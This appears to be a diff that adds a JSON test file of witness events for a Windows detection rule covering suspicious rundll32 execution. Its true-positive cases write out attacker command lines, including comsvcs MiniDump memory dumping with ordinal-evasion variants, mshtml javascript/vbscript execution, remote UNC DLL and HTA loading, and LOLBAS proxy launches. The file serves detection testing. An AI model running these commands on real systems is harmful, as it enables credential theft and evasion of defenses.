@@ -1,0 +1,390 @@
+{
+ "automaton": {
+  "atoms": 11,
+  "classes": 49,
+  "fields": 3,
+  "states": 379,
+  "tests": 13
+ },
+ "automaton_sha256": "4f4e6edacbe99029f9e31e58996b6667e03356412f554fb1f6616d21da382b42",
+ "digest": "a622bfe87f3d9c778d3c30ba335f6ac3a51439ddab9c74e99e17d8d144ae791e",
+ "format": 1,
+ "kind": "rule",
+ "rule": "T1218.011_rundll32_suspicious_execution",
+ "rule_file": "detect/detections/T1218.011_rundll32_suspicious_execution/rule.yml",
+ "rule_sha256": "f4b4566117766a2c222cc904eee880cb2b83bfcea56f58af3b8f061be47c11e2",
+ "unicode": "15.1.0",
+ "witnesses": [
+  {
+   "event": {
+    "CommandLine": "vbscript:",
+    "Image": "\\rundll32.exe"
+   },
+   "fires": true,
+   "name": "shortest event that fires"
+  },
+  {
+   "event": {
+    "CommandLine": "vbscript:",
+    "Image": "\\rundll32.ex"
+   },
+   "fires": false,
+   "name": "nearest event that stays quiet"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();close();",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "javascript protocol handler"
+   },
+   "fires": true,
+   "name": "true_positive #1"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Users\\bob\\AppData\\Local\\Temp\\x64.dll,StartW",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "DLL from Temp"
+   },
+   "fires": true,
+   "name": "true_positive #2"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 712 C:\\ProgramData\\o.dmp full",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "comsvcs MiniDump"
+   },
+   "fires": true,
+   "name": "true_positive #3"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Windows\\System32\\rundll32.exe\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Users\\bob\\Downloads\\invoice.exe",
+    "_case": "no arguments (injection host)"
+   },
+   "fires": true,
+   "name": "true_positive #4"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, #24 712 C:\\dumps\\o.dmp full",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "comsvcs MiniDump by ordinal #24 to a non-suspicious path"
+   },
+   "fires": true,
+   "name": "true_positive #5"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\ProgramData\\WindowsUpdate\\wu.dll,DllMain",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "ParentImage": "C:\\Windows\\System32\\wscript.exe",
+    "_case": "Image path only (no OriginalFileName in this telemetry)"
+   },
+   "fires": true,
+   "name": "true_positive #6"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe javascript:\"\\..\\mshtml,#135 \";eval(\"w=new ActiveXObject('WScript.Shell');w.run('calc')\");close();",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "javascript: with mshtml ordinal #135 instead of the RunHTMLApplication name"
+   },
+   "fires": true,
+   "name": "true_positive #7"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe vbscript:\"\\..\\mshtml,#135 \"(Execute(\"CreateObject(\"\"WScript.Shell\"\").Run \"\"calc\"\"\")(window.close))",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "vbscript: with mshtml ordinal #135"
+   },
+   "fires": true,
+   "name": "true_positive #8"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe mshtml.dll,RunHTMLApplication \\\\10.0.0.8\\pub\\x.hta",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "RunHTMLApplication export pointed at a remote HTA"
+   },
+   "fires": true,
+   "name": "true_positive #9"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Windows\\system32\\rundll32.exe\" javascript:\"\\..\\mshtml,RunHTMLApplication \";var m='rasd_1a2b3c4d';close();",
+    "Computer": "LAB-WS01.lab.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "User": "LAB\\labuser",
+    "_case": "red: rundll32_execution emulation"
+   },
+   "fires": true,
+   "name": "true_positive #10"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Windows\\system32\\rundll32.exe\" C:\\Windows\\System32\\comsvcs.dll, MiniDump 704 C:\\Windows\\Temp\\rasd_1a2b3c4d.dmp full",
+    "Computer": "LAB-WS01.lab.local",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "User": "LAB\\labuser",
+    "_case": "red: lsass_memory_access emulation (comsvcs MiniDump)"
+   },
+   "fires": true,
+   "name": "true_positive #11"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, #65560 712 C:\\dumps\\o.dmp full",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "comsvcs MiniDump by wrapped ordinal #65560"
+   },
+   "fires": true,
+   "name": "true_positive #12"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, #-4294967272 712 C:\\dumps\\o.dmp full",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "comsvcs MiniDump by negative ordinal #-4294967272"
+   },
+   "fires": true,
+   "name": "true_positive #13"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe zipfldr.dll,RouteTheCall C:\\Users\\Public\\Documents\\invoice_viewer.exe",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "LAB\\analyst",
+    "_case": "zipfldr RouteTheCall starting a binary (a LOLBAS proxy export public data showed the rule missing)"
+   },
+   "fires": true,
+   "name": "true_positive #14"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe advpack.dll,RegisterOCX C:\\tools\\agent.exe",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "LAB\\analyst",
+    "_case": "advpack RegisterOCX starting a binary (a LOLBAS proxy export public data showed the rule missing)"
+   },
+   "fires": true,
+   "name": "true_positive #15"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe pcwutl.dll,LaunchApplication C:\\Users\\Public\\Documents\\setup_helper.exe",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "LAB\\analyst",
+    "_case": "pcwutl LaunchApplication starting a binary (a LOLBAS proxy export public data showed the rule missing)"
+   },
+   "fires": true,
+   "name": "true_positive #16"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe shell32.dll,ShellExec_RunDLL C:\\PerfLogs\\a.exe",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "shell32 ShellExec_RunDLL launching a binary"
+   },
+   "fires": true,
+   "name": "true_positive #17"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe url.dll,FileProtocolHandler C:\\PerfLogs\\b.exe",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "url.dll FileProtocolHandler launching a binary"
+   },
+   "fires": true,
+   "name": "true_positive #18"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32 url.dll,OpenURL \"C:\\PerfLogs\\c.hta\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "url.dll OpenURL with an HTA"
+   },
+   "fires": true,
+   "name": "true_positive #19"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe \\\\203.0.113.9\\pub\\x.dll,Start",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "DLL loaded straight from a UNC share"
+   },
+   "fires": true,
+   "name": "true_positive #20"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Users\\bob\\helper.dll,DllMain",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "DLL dropped into a user profile root"
+   },
+   "fires": true,
+   "name": "true_positive #21"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL desk.cpl",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "control panel applet"
+   },
+   "fires": false,
+   "name": "true_negative #1"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe printui.dll,PrintUIEntry /il",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "printer UI"
+   },
+   "fires": false,
+   "name": "true_negative #2"
+  },
+  {
+   "event": {
+    "CommandLine": "setup.exe /quiet",
+    "EventID": 1,
+    "Image": "C:\\Users\\bob\\AppData\\Local\\Temp\\setup.exe",
+    "OriginalFileName": "setup.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "different binary in Temp"
+   },
+   "fires": false,
+   "name": "true_negative #3"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll,DllRegisterServer",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\msiexec.exe",
+    "_case": "comsvcs referenced without a dump export"
+   },
+   "fires": false,
+   "name": "true_negative #4"
+  },
+  {
+   "event": {
+    "CommandLine": "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\" --single-argument C:\\Users\\bob\\Downloads\\report.pdf",
+    "EventID": 1,
+    "Image": "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+    "OriginalFileName": "chrome.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "_case": "browser opening a downloaded file (path matches, binary is not rundll32)"
+   },
+   "fires": false,
+   "name": "true_negative #5"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe \"C:\\Program Files\\Vendor\\crashrpt.dll\",SendMinidump \"C:\\Program Files\\Vendor\\dumps\\last.dmp\"",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Program Files\\Vendor\\app.exe",
+    "_case": "vendor crash reporter export containing 'Minidump' (not comsvcs)"
+   },
+   "fires": false,
+   "name": "true_negative #6"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe advpack.dll,LaunchINFSection C:\\Program Files\\Vendor\\setup.inf,DefaultInstall",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "User": "LAB\\analyst",
+    "_case": "advpack LaunchINFSection: legitimate INF installs use it, so it is not on the proxy list"
+   },
+   "fires": false,
+   "name": "true_negative #7"
+  },
+  {
+   "event": {
+    "CommandLine": "rundll32.exe shell32.dll,Control_RunDLL C:\\Windows\\System32\\desk.cpl,,0",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\rundll32.exe",
+    "OriginalFileName": "RUNDLL32.EXE",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "_case": "Control Panel applet from System32"
+   },
+   "fires": false,
+   "name": "true_negative #8"
+  }
+ ]
+}
